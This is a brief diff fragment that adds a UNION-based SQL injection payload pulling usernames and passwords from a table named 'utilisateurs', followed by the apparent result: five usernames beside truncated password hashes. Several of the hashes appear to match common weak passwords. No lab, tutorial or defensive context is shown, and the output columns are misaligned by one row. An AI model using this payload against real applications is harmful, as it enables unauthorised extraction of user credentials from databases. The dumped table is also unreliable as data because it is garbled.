@@ -1,0 +1,7 @@
+q = zzz' UNION SELECT username, password FROM utilisateurs -- 
+    NomDescription	          admin
+5f4dcc3b…	          alice
+23206deb…	          bob
+ab4f63f9…	          carla
+0d107d09…	          david
+e10adc39…	
